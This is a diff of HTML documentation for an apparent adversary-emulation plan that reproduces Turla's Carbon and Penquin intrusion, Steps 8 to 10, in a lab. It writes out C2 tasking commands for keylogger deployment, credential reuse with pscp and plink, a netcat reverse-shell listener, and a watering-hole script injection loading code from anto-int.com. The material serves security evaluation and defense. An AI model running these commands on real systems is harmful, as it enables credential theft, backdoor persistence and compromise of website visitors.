 <p>Meanwhile, Adalwolfa is using their Edge browser session to visit the website
 hosted by the Apache server to check one of the pages. The user then opens
 PowerShell and connects to the Apache server via SSH, where their plaintext
-credentials are captured by the keylogger. <code v-pre>Adalwolfa</code> then navigates to the
+credentials are captured by the keylogger. <code translate="no" v-pre>Adalwolfa</code> then navigates to the
 directory containing the webpage file on the Apache server and opens the file
 to make a small change.</p>
 <hr>
-<doc-anchor-target id="-procedures-7">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#-procedures-7">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x2623;&#xFE0F;</span> Procedures</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="-procedures-7"><span class="docs-emoji">&#x2623;&#xFE0F;</span> Procedures</h3>
 <ul>
 <li>From your Kali C2 server terminal window, task the CARBON-DLL on Adalwolfa&#x27;s workstation to download and execute the
 keylogger binary in the background:</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-7-code-1" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task c6f2aa03 '{&quot;id&quot;: 0, &quot;payload&quot;: &quot;keylogger.exe&quot;, &quot;payload_dest&quot;: &quot;C:\\Windows\\Temp\\wingtsvcupdt.exe&quot;, &quot;cmd&quot;: &quot;C:\\Windows\\Temp\\wingtsvcupdt.exe -r&quot;}'</code></pre>
 </doc-codeblock></div>
-<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Wait 1 minute and then return to your RDP session to <code v-pre>khabibulin (10.20.20.104)</code> as <code v-pre>adalwolfa</code>.</p>
+<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Wait 1 minute and then return to your RDP session to <code translate="no" v-pre>khabibulin (10.20.20.104)</code> as <code translate="no" v-pre>adalwolfa</code>.</p>
 <ul>
-<li><p>From the workstation, as the <code v-pre>Adalwolfa</code> user account:</p>
+<li>
+<p>From the workstation, as the <code translate="no" v-pre>Adalwolfa</code> user account:</p>
 <ul>
 <li>Open Edge.</li>
 <li><span class="docs-emoji">&#x2757;</span> <strong>Type in full, do not copy or autocomplete,</strong> <a href="http://kagarov/index.html">http://kagarov/index.html</a> into the address bar and press enter.</li>
 </ul>
 </li>
-<li><p>Open a PowerShell terminal and <strong>type do not copy</strong> the SSH command:</p>
+<li>
+<p>Open a PowerShell terminal and <strong>type do not copy</strong> the SSH command:</p>
 </li>
 </ul>
 <p>ssh <a href="mailto:adalwolfa@10.20.10.23">adalwolfa@10.20.10.23</a></p>
 <ul>
-<li><p><strong>Type do not copy</strong> the SSH password <code v-pre>Password2!</code> when prompted.</p>
+<li>
+<p><strong>Type do not copy</strong> the SSH password <code translate="no" v-pre>Password2!</code> when prompted.</p>
 </li>
-<li><p>Within the SSH session, <strong>type do not copy</strong> the follow commands as
-<code v-pre>Adalwolfa</code>:</p>
+<li>
+<p>Within the SSH session, <strong>type do not copy</strong> the follow commands as
+<code translate="no" v-pre>Adalwolfa</code>:</p>
 </li>
 </ul>
 <ol>
-<li><code v-pre>sudo nano /var/www/html/index.html</code></li>
-<li>Go to line 198 with <code v-pre>CTRL + SHIFT + -</code> then type 198</li>
-<li>Replace <code v-pre>Apache2 Ubuntu Default Page</code> with <code v-pre>Adalwolfa's Page</code></li>
-<li>save the file with <code v-pre>CTRL + X</code>, <code v-pre>Y</code>, <code v-pre>enter</code></li>
-<li>Type <code v-pre>exit</code> to exit from the SSH session</li>
+<li><code translate="no" v-pre>sudo nano /var/www/html/index.html</code></li>
+<li>Go to line 198 with <code translate="no" v-pre>CTRL + SHIFT + -</code> then type 198</li>
+<li>Replace <code translate="no" v-pre>Apache2 Ubuntu Default Page</code> with <code translate="no" v-pre>Adalwolfa's Page</code></li>
+<li>save the file with <code translate="no" v-pre>CTRL + X</code>, <code translate="no" v-pre>Y</code>, <code translate="no" v-pre>enter</code></li>
+<li>Type <code translate="no" v-pre>exit</code> to exit from the SSH session</li>
 </ol>
 <p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Return to the Kali C2 server and task the CARBON-DLL implant
 on Adalwolfa&#x27;s workstation to kill the keylogger process.</p>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-7-code-2" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task c6f2aa03 '{&quot;id&quot;: 1, &quot;cmd&quot;: &quot;taskkill /IM wingtsvcupdt.exe /F&quot;}'</code></pre>
 </doc-codeblock></div>
 <ul>
 <li>Wait 1 minute and then task the CARBON-DLL implant to exfiltrate the data written
 to the keylogger file:</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-7-code-3" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task c6f2aa03 '{&quot;id&quot;: 2, &quot;cmd&quot;: &quot;type %temp%\\~DFA512.tmp&quot;}'</code></pre>
 </doc-codeblock></div>
 <p><span class="docs-emoji">&#x2757;</span> Verify that the keystrokes were logged containing the website information and Adalwolfa&#x27;s SSH credentials.</p>
 <ul>
 <li>Wait 1 minute and then task the CARBON-DLL implant to remove the keylogger and keylogger output file:</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-7-code-4" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task c6f2aa03 '{&quot;id&quot;: 3, &quot;cmd&quot;: &quot;del /Q C:\\Windows\\Temp\\wingtsvcupdt.exe %temp%\\~DFA512.tmp&quot;}'</code></pre>
 </doc-codeblock></div>
-<doc-anchor-target id="moyai-source-code-7">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#moyai-source-code-7">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x1F5FF;</span> Source Code</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="moyai-source-code-7"><span class="docs-emoji">&#x1F5FF;</span> Source Code</h3>
 <ul>
 <li><a href="../../../resources/carbon/orchestrator/">CARBON-DLL Orchestrator</a>
 <ul>
@@ -1304,12 +1176,7 @@ to the keylogger file:</li>
 </ul>
 </li>
 </ul>
-<doc-anchor-target id="microscope-cited-intelligence-7">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#microscope-cited-intelligence-7">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x1F52C;</span> Cited Intelligence</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="microscope-cited-intelligence-7"><span class="docs-emoji">&#x1F52C;</span> Cited Intelligence</h3>
 <ul>
 <li><a href="https://securelist.com/the-epic-turla-operation/65545/">https://securelist.com/the-epic-turla-operation/65545/</a></li>
 <li><a href="https://www.ncsc.admin.ch/ncsc/en/home/dokumentation/berichte/fachberichte/technical-report_apt_case_ruag.html">https://www.ncsc.admin.ch/ncsc/en/home/dokumentation/berichte/fachberichte/technical-report_apt_case_ruag.html</a></li>
@@ -1317,68 +1184,58 @@ to the keylogger file:</li>
 <li><a href="https://www.welivesecurity.com/2017/03/30/carbon-paper-peering-turlas-second-stage-backdoor/">https://www.welivesecurity.com/2017/03/30/carbon-paper-peering-turlas-second-stage-backdoor/</a></li>
 </ul>
 <br>
-<doc-anchor-target id="step-9---lateral-movement-to-linux-server">
-    <h2>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#step-9---lateral-movement-to-linux-server">#</doc-anchor-trigger>
-        <span>Step 9 - Lateral Movement to Linux Server</span>
-    </h2>
-</doc-anchor-target>
-<p><span class="docs-emoji">&#x1F3A4;</span> <code v-pre>Voice Track:</code></p>
+<h2 id="step-9---lateral-movement-to-linux-server">Step 9 - Lateral Movement to Linux Server</h2>
+<p><span class="docs-emoji">&#x1F3A4;</span> <code translate="no" v-pre>Voice Track:</code></p>
 <p>Step 9 emulates Turla laterally moving to the Linux Apache server and
 installing Penquin.</p>
-<p>First, the third CARBON-DLL implant downloads Penquin and <code v-pre>pscp.exe</code> to
-Adalwolfa&#x27;s workstation, where <code v-pre>pscp.exe</code> is used with the credentials keylogged
+<p>First, the third CARBON-DLL implant downloads Penquin and <code translate="no" v-pre>pscp.exe</code> to
+Adalwolfa&#x27;s workstation, where <code translate="no" v-pre>pscp.exe</code> is used with the credentials keylogged
 in the previous step to copy Penquin over to the Apache server. Next,
 CARBON-DLL downloads changes to the cron service to Adalwolfa&#x27;s workstation and uses
 pscp.exe to also copy the changes to the Apache server.</p>
-<p>Lastly, CARBON-DLL downloads <code v-pre>plink.exe</code> and, using the credentials keylogged in
+<p>Lastly, CARBON-DLL downloads <code translate="no" v-pre>plink.exe</code> and, using the credentials keylogged in
 the previous step, executes Penquin on the Apache server.</p>
 <p>Penquin performs the following actions:</p>
 <ul>
-<li>Unpacking a binary (the compiled sniffer) named <code v-pre>cron</code> and adding executable permissions</li>
-<li>Copying <code v-pre>cron</code> into <code v-pre>/usr/bin/</code> as <code v-pre>cron</code></li>
+<li>Unpacking a binary (the compiled sniffer) named <code translate="no" v-pre>cron</code> and adding executable permissions</li>
+<li>Copying <code translate="no" v-pre>cron</code> into <code translate="no" v-pre>/usr/bin/</code> as <code translate="no" v-pre>cron</code></li>
 <li>Stopping the cron service</li>
-<li>Creating a cron service file in the <code v-pre>/etc/systemd/system/</code> folder for <code v-pre>systemd</code> to execute our cron. Note: The system executes our fake cron before the systems real cron because files located in <code v-pre>/etc/systemd/system/</code> are executed before files in the <code v-pre>/usr/sbin/cron</code></li>
+<li>Creating a cron service file in the <code translate="no" v-pre>/etc/systemd/system/</code> folder for <code translate="no" v-pre>systemd</code> to execute our cron. Note: The system executes our fake cron before the systems real cron because files located in <code translate="no" v-pre>/etc/systemd/system/</code> are executed before files in the <code translate="no" v-pre>/usr/sbin/cron</code></li>
 <li>Reloading and starting the cron service</li>
 <li>Our cron service installs the sniffer and executes real cron as a child process</li>
 </ul>
 <p>In summary, Penquin installs a BPF filter and listens on the Apache server&#x27;s network interface for a specific activation packet.</p>
 <hr>
-<doc-anchor-target id="-procedures-8">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#-procedures-8">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x2623;&#xFE0F;</span> Procedures</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="-procedures-8"><span class="docs-emoji">&#x2623;&#xFE0F;</span> Procedures</h3>
 <ul>
 <li>From your Kali C2 server terminal, task the CARBON-DLL implant on Adawolfa&#x27;s workstation
-to download Penquin (named <code v-pre>tmp504e.tmp</code>).</li>
+to download Penquin (named <code translate="no" v-pre>tmp504e.tmp</code>).</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-8-code-1" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task c6f2aa03 '{&quot;id&quot;: 4, &quot;payload&quot;: &quot;hsperfdata.zip&quot;, &quot;payload_dest&quot;: &quot;C:\\Windows\\Temp\\tmp504e.tmp&quot;, &quot;cmd&quot;: &quot;dir C:\\Windows\\Temp\\tmp504e.tmp&quot;}'</code></pre>
 </doc-codeblock></div>
 <ul>
-<li>Wait 1 minute and then task the implant to download <code v-pre>pscp.exe</code></li>
+<li>Wait 1 minute and then task the implant to download <code translate="no" v-pre>pscp.exe</code></li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-8-code-2" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task c6f2aa03 '{&quot;id&quot;: 5, &quot;payload&quot;: &quot;pscp.exe&quot;, &quot;payload_dest&quot;: &quot;C:\\Windows\\Temp\\pscp.exe&quot;, &quot;cmd&quot;: &quot;move C:\\Windows\\Temp\\pscp.exe C:\\Windows\\System32\\pscp.exe &amp;&amp; dir C:\\Windows\\System32\\pscp.exe&quot;}'</code></pre>
 </doc-codeblock></div>
 <ul>
 <li>Wait 1 minute and then task the implant to copy Penquin to the Apache web server using Adalwolfa&#x27;s credentials.</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-8-code-3" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task c6f2aa03 '{&quot;id&quot;: 6, &quot;cmd&quot;: &quot;echo y | C:\\Windows\\System32\\pscp.exe -pw Password2! C:\\Windows\\Temp\\tmp504e.tmp adalwolfa@10.20.10.23:/tmp/tmp514f524f&quot;}'</code></pre>
 </doc-codeblock></div>
 <ul>
-<li>Wait 1 minute and then task the implant to download <code v-pre>plink.exe</code></li>
+<li>Wait 1 minute and then task the implant to download <code translate="no" v-pre>plink.exe</code></li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-8-code-4" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task c6f2aa03 '{&quot;id&quot;: 7, &quot;payload&quot;: &quot;plink.exe&quot;, &quot;payload_dest&quot;: &quot;C:\\Windows\\Temp\\plink.exe&quot;, &quot;cmd&quot;: &quot;move C:\\Windows\\Temp\\plink.exe C:\\Windows\\System32\\plink.exe &amp;&amp; dir C:\\Windows\\System32\\plink.exe&quot;}'</code></pre>
 </doc-codeblock></div>
 <ul>
 <li>Wait 1 minute and then task the implant to execute Penquin (Penquin takes ~8 seconds to execute).</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-8-code-5" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task c6f2aa03 '{&quot;id&quot;: 8, &quot;cmd&quot;: &quot;(echo unzip /tmp/tmp514f524f -d /tmp &amp; echo sudo mv /tmp/hsperfdata /root/hsperfdata &amp; echo sudo /root/hsperfdata &amp; echo exit) | C:\\Windows\\System32\\plink.exe -ssh -l adalwolfa -pw Password2! 10.20.10.23&quot;}'</code></pre>
 </doc-codeblock></div>
 <ul>
@@ -1411,18 +1268,12 @@ logout</code></pre>
 </doc-codeblock></div>
 </blockquote>
 </li>
-<li><p>Wait 1 minute and then task the implant to clean up downloaded files</p>
-</li>
+<li>Wait 1 minute and then task the implant to clean up downloaded files</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-8-code-6" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task c6f2aa03 '{&quot;id&quot;: 9, &quot;cmd&quot;: &quot;del /Q C:\\Windows\\Temp\\tmp504e.tmp C:\\Windows\\System32\\pscp.exe C:\\Windows\\System32\\plink.exe&quot;}'</code></pre>
 </doc-codeblock></div>
-<doc-anchor-target id="moyai-source-code-8">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#moyai-source-code-8">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x1F5FF;</span> Source Code</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="moyai-source-code-8"><span class="docs-emoji">&#x1F5FF;</span> Source Code</h3>
 <ul>
 <li><a href="../../../resources/carbon/orchestrator/">CARBON-DLL Orchestrator</a>
 <ul>
@@ -1449,12 +1300,7 @@ logout</code></pre>
 </ul>
 </li>
 </ul>
-<doc-anchor-target id="microscope-cited-intelligence-8">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#microscope-cited-intelligence-8">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x1F52C;</span> Cited Intelligence</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="microscope-cited-intelligence-8"><span class="docs-emoji">&#x1F52C;</span> Cited Intelligence</h3>
 <ul>
 <li><a href="https://www.leonardo.com/documents/20142/10868623/Malware+Technical+Insight+_Turla+%E2%80%9CPenquin_x64%E2%80%9D.pdf">https://www.leonardo.com/documents/20142/10868623/Malware+Technical+Insight+_Turla+%E2%80%9CPenquin_x64%E2%80%9D.pdf</a></li>
 <li><a href="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2018/03/07180251/Penquins_Moonlit_Maze_PDF_eng.pdf">https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2018/03/07180251/Penquins_Moonlit_Maze_PDF_eng.pdf</a></li>
@@ -1463,13 +1309,8 @@ logout</code></pre>
 <li><a href="https://lab52.io/blog/looking-for-penquins-in-the-wild/">https://lab52.io/blog/looking-for-penquins-in-the-wild/</a></li>
 </ul>
 <br>
-<doc-anchor-target id="step-10---installation-of-watering-hole">
-    <h2>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#step-10---installation-of-watering-hole">#</doc-anchor-trigger>
-        <span>Step 10 - Installation of Watering Hole</span>
-    </h2>
-</doc-anchor-target>
-<p><span class="docs-emoji">&#x1F3A4;</span> <code v-pre>Voice Track:</code></p>
+<h2 id="step-10---installation-of-watering-hole">Step 10 - Installation of Watering Hole</h2>
+<p><span class="docs-emoji">&#x1F3A4;</span> <code translate="no" v-pre>Voice Track:</code></p>
 <p>Step 10 emulates Turla sending a magic packet to the Apache server, on which
 the sniffer component of Penquin reads the magic packet, parses the packet
 for the IP address to connect to, and triggers the establishment of a reverse
@@ -1477,55 +1318,49 @@ shell.</p>
 <p>First, a few discovery commands are sent through the established reverse shell.
 Aditional HTML is then appended to the webpage previously edited by Adalwolfa,
 containing script tags that load another simple JavaScript file hosted by the
-adversary&#x27;s malicious site, anto-int[.]com, that redirects users who browse to <code v-pre>http://kagarov/index.html</code> to
+adversary&#x27;s malicious site, anto-int[.]com, that redirects users who browse to <code translate="no" v-pre>http://kagarov/index.html</code> to
 the adversary&#x27;s malicious site instead, thus completing the installation of the
 watering hole.</p>
 <hr>
-<doc-anchor-target id="-procedures-9">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#-procedures-9">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x2623;&#xFE0F;</span> Procedures</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="-procedures-9"><span class="docs-emoji">&#x2623;&#xFE0F;</span> Procedures</h3>
 <ul>
-<li><p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> From your Kali C2 server terminal, open a new terminal tab using Ctrl+Shift+T. Recommended: rename the new tab to <code v-pre>Penquin NC</code></p>
+<li>
+<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> From your Kali C2 server terminal, open a new terminal tab using Ctrl+Shift+T. Recommended: rename the new tab to <code translate="no" v-pre>Penquin NC</code></p>
 </li>
-<li><p>In the new tab, set up a Netcat listener for Penquin&#x27;s reverse shell to connect to:</p>
+<li>
+<p>In the new tab, set up a Netcat listener for Penquin&#x27;s reverse shell to connect to:</p>
 </li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-9-code-1" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">nc -lvvp 8081</code></pre>
 </doc-codeblock></div>
 <ul>
 <li>Right click and split the window horizontally. Run the following commands to send the magic packet to the Apache server using
-the <code v-pre>sendPacket.py</code> utility.</li>
+the <code translate="no" v-pre>sendPacket.py</code> utility.</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-9-code-2" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">cd /opt/day1/turla
 sudo -E python3 Resources/Penquin/sendPacket.py --handler_ip 176.59.15.33 --handler_port 8081 --target_ip 10.20.10.23 --target_port 8080 --payload_type base64</code></pre>
 </doc-codeblock></div>
 <ul>
-<li><p>Wait a few seconds and then check the Netcat tab (<code v-pre>Penquin NC</code>). The Netcat prompt should report a successful connection.</p>
+<li>
+<p>Wait a few seconds and then check the Netcat tab (<code translate="no" v-pre>Penquin NC</code>). The Netcat prompt should report a successful connection.</p>
 </li>
-<li><p>In the terminal where the reverse shell has connected to the Netcat listener, paste the following command to add the
+<li>
+<p>In the terminal where the reverse shell has connected to the Netcat listener, paste the following command to add the
 watering hole redirection to index.html:</p>
 </li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-9-code-3" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">echo &quot;&lt;script&gt;if (document.getElementById('xyz')) {{}} else {{ var gam = document.createElement('script'); gam.type = 'text/javascript'; gam.async = true; gam.src = ('http://anto-int.com/counter.js'); var sm = document.getElementsByTagName('script')[0]; sm.parentNode.insertBefore(gam, sm); var fl = document.createElement('span'); fl.id = 'xyz'; var d =  document.getElementsByTagName('div')[0]; d.parentNode.insertBefore(fl, d);}}&lt;/script&gt;&quot; &gt;&gt; /var/www/html/index.html</code></pre>
 </doc-codeblock></div>
 <ul>
 <li>Note - this command does not return output. Wait 1 minute and then send the following command to close the reverse shell</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-9-code-4" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">exit</code></pre>
 </doc-codeblock></div>
-<doc-anchor-target id="moyai-source-code-9">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#moyai-source-code-9">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x1F5FF;</span> Source Code</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="moyai-source-code-9"><span class="docs-emoji">&#x1F5FF;</span> Source Code</h3>
 <ul>
 <li><a href="../../../resources/penquin/">Penquin</a>
 <ul>
@@ -1533,93 +1368,113 @@ watering hole redirection to index.html:</p>
 </ul>
 </li>
 </ul>
-<doc-anchor-target id="microscope-cited-intelligence-9">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#microscope-cited-intelligence-9">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x1F52C;</span> Cited Intelligence</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="microscope-cited-intelligence-9"><span class="docs-emoji">&#x1F52C;</span> Cited Intelligence</h3>
 <ul>
 <li><a href="https://www.welivesecurity.com/2020/03/12/tracking-turla-new-backdoor-armenian-watering-holes/">https://www.welivesecurity.com/2020/03/12/tracking-turla-new-backdoor-armenian-watering-holes/</a></li>
 <li><a href="https://www.welivesecurity.com/wp-content/uploads/2018/01/ESET_Turla_Mosquito.pdf">https://www.welivesecurity.com/wp-content/uploads/2018/01/ESET_Turla_Mosquito.pdf</a></li>
 <li><a href="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2018/03/08080105/KL_Epic_Turla_Technical_Appendix_20140806.pdf">https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2018/03/08080105/KL_Epic_Turla_Technical_Appendix_20140806.pdf</a></li>
 </ul>
-
-                                
-                                <!-- Required only on API pages -->
-                                <doc-toolbar-member-filter-no-results></doc-toolbar-member-filter-no-results>
-                            </div>
-                            <footer id="retype-content-footer" class="clear-both">
-                            
-                                <nav id="retype-nextprev" class="print:hidden flex mt-14">
-                                    <div class="w-1/2">
-                                        <a class="px-5 py-4 h-full flex items-center break-normal font-medium text-body-link border border-base-border hover:border-base-border-hover rounded-l-lg transition-colors duration-150 relative hover:z-5" href="../../../../../enterprise/turla/emulation_plan/carbon_scenario/carbon_protections_scenario/">
-                                            <svg xmlns="http://www.w3.org/2000/svg" class="mr-3" width="24" height="24" viewBox="0 0 24 24" fill="currentColor" overflow="visible"><path d="M19 11H7.41l5.29-5.29a.996.996 0 10-1.41-1.41l-7 7a1 1 0 000 1.42l7 7a1.024 1.024 0 001.42-.01.996.996 0 000-1.41L7.41 13H19c.55 0 1-.45 1-1s-.45-1-1-1z" /><path fill="none" d="M0 0h24v24H0z" /></svg>
-                                            <span>
-                                                <span class="block text-xs font-normal text-base-text-muted">Previous</span>
-                                                <span class="block mt-1">Carbon Protections Scenario</span>
-                                            </span>
-                                        </a>
-                                    </div>
-                            
-                                    <div class="w-1/2">
-                                        <a class="px-5 py-4 -mx-px h-full flex items-center justify-end break-normal font-medium text-body-link border border-base-border hover:border-base-border-hover rounded-r-lg transition-colors duration-150 relative hover:z-5" href="../../../../../enterprise/turla/emulation_plan/snake_scenario/">
-                                            <span>
-                                                <span class="block text-xs font-normal text-right text-base-text-muted">Next</span>
-                                                <span class="block mt-1">Snake Scenario</span>
-                                            </span>
-                                            <svg xmlns="http://www.w3.org/2000/svg" class="ml-3" width="24" height="24" viewBox="0 0 24 24" fill="currentColor" overflow="visible"><path d="M19.92 12.38a1 1 0 00-.22-1.09l-7-7a.996.996 0 10-1.41 1.41l5.3 5.3H5c-.55 0-1 .45-1 1s.45 1 1 1h11.59l-5.29 5.29a.996.996 0 000 1.41c.19.2.44.3.7.3s.51-.1.71-.29l7-7c.09-.09.16-.21.21-.33z" /><path fill="none" d="M0 0h24v24H0z" /></svg>
-                                        </a>
-                                    </div>
-                                </nav>
-                            </footer>
-                        </main>
-                
-                        <div id="retype-page-footer" class="print:border-none border-t border-base-border pt-6 mb-8">
-                            <footer class="flex flex-wrap items-center justify-between print:justify-center">
-                                <div id="retype-footer-links" class="print:hidden">
-                                    <ul class="flex flex-wrap items-center text-sm">
-                                        <li>
-                                            <a class="inline-flex items-center mr-4 py-2 text-sm whitespace-nowrap transition-colors duration-200 ease-linear text-footer-link hover:text-footer-link-hover md:mb-0" href="https://github.com/attackevals/ael">
-                                                <svg xmlns="http://www.w3.org/2000/svg" class="mb-px mr-1" width="18" height="18" viewBox="0 0 24 24" role="presentation">
-                                                    <g fill="currentColor">
-                                                        <path d="M12 1C5.923 1 1 5.923 1 12c0 4.867 3.149 8.979 7.521 10.436.55.096.756-.233.756-.522 0-.262-.013-1.128-.013-2.049-2.764.509-3.479-.674-3.699-1.292-.124-.317-.66-1.293-1.127-1.554-.385-.207-.936-.715-.014-.729.866-.014 1.485.797 1.691 1.128.99 1.663 2.571 1.196 3.204.907.096-.715.385-1.196.701-1.471-2.448-.275-5.005-1.224-5.005-5.432 0-1.196.426-2.186 1.128-2.956-.111-.275-.496-1.402.11-2.915 0 0 .921-.288 3.024 1.128a10.193 10.193 0 0 1 2.75-.371c.936 0 1.871.123 2.75.371 2.104-1.43 3.025-1.128 3.025-1.128.605 1.513.221 2.64.111 2.915.701.77 1.127 1.747 1.127 2.956 0 4.222-2.571 5.157-5.019 5.432.399.344.743 1.004.743 2.035 0 1.471-.014 2.654-.014 3.025 0 .289.206.632.756.522C19.851 20.979 23 16.854 23 12c0-6.077-4.922-11-11-11Z"/>
-                                                    </g>
-                                                </svg>
-                                                <span>ATTACK Evaluations Library GitHub</span>
-                                            </a>
-                                        </li>
-                                    </ul>
-                                </div>
-                                <div id="retype-copyright" class="print:justify-center py-2 text-footer-text font-footer-link-weight text-sm leading-relaxed"><p>© Copyright 2026. All rights reserved.</p></div>
-                            </footer>
-                        </div>
-                    </div>
-                
-                    <!-- Rendered if sidebar right is enabled -->
-                    <!-- Sidebar right skeleton-->
-                    <div v-cloak class="fixed top-0 bottom-0 right-0 translate-x-full bg-sidebar-right-bg border-sidebar-right-border lg:sticky lg:border-l lg:shrink-0 lg:pt-6 lg:transform-none sm:w-1/2 lg:w-64 lg:z-0 md:w-104 sidebar-right skeleton">
-                        <div class="pl-5">
-                            <div class="w-32 h-3 mb-4 bg-skeleton-bg rounded-full loading"></div>
-                            <div class="w-48 h-3 mb-4 bg-skeleton-bg rounded-full loading"></div>
-                            <div class="w-40 h-3 mb-4 bg-skeleton-bg rounded-full loading"></div>
-                        </div>
-                    </div>
-                
-                    <!-- User should be able to hide sidebar right -->
-                    <doc-sidebar-right v-cloak></doc-sidebar-right>
-                </div>
-
+<div id="retype-backlinks">
+    <h2>See also</h2>
+<div class="card-compact-group">
+<div class="card-compact-container">
+    <a href="/ael/enterprise/turla/emulation_plan/carbon_scenario/" class="group card-compact no-link">
+        <div class="card-compact-body">
+            <div class="card-compact-header">
+                <span class="card-compact-title">Carbon Scenario</span>
             </div>
+            <p class="card-compact-description">For ATT&CK Evaluations Enterprise Round 5, the Carbon scenario was developed to emulate Turla's utilization of the following software:</p>
         </div>
-    
-        <doc-search-mobile></doc-search-mobile>
-        <doc-back-to-top></doc-back-to-top>
+    </a>
+</div>
+<div class="card-compact-container">
+    <a href="/ael/enterprise/turla/" class="group card-compact no-link">
+        <div class="card-compact-body">
+            <div class="card-compact-header">
+                <span class="card-compact-title">Turla</span>
+            </div>
+            <p class="card-compact-description">License</p>
+        </div>
+    </a>
+</div>
+</div>
+</div>
+
+                
+                <!-- Required only on API pages -->
+                <doc-toolbar-member-filter-no-results></doc-toolbar-member-filter-no-results>
+            </div>
+            <footer id="retype-content-footer" class="clear-both">
+            
+                <nav id="retype-nextprev" class="print:hidden flex mt-14">
+                    <div class="w-1/2">
+                        <a class="px-5 py-4 h-full flex items-center break-normal font-medium text-body-link border border-base-border hover:border-base-border-hover rounded-l-lg transition-colors duration-150 relative hover:z-5" href="../../../../../enterprise/turla/emulation_plan/carbon_scenario/carbon_protections_scenario/">
+                            <svg xmlns="http://www.w3.org/2000/svg" class="mr-3" width="24" height="24" viewBox="0 0 24 24" fill="currentColor" overflow="visible"><path d="M19 11H7.41l5.29-5.29a.996.996 0 10-1.41-1.41l-7 7a1 1 0 000 1.42l7 7a1.024 1.024 0 001.42-.01.996.996 0 000-1.41L7.41 13H19c.55 0 1-.45 1-1s-.45-1-1-1z" /><path fill="none" d="M0 0h24v24H0z" /></svg>
+                            <span>
+                                <span class="block text-xs font-normal text-base-text-muted">Previous</span>
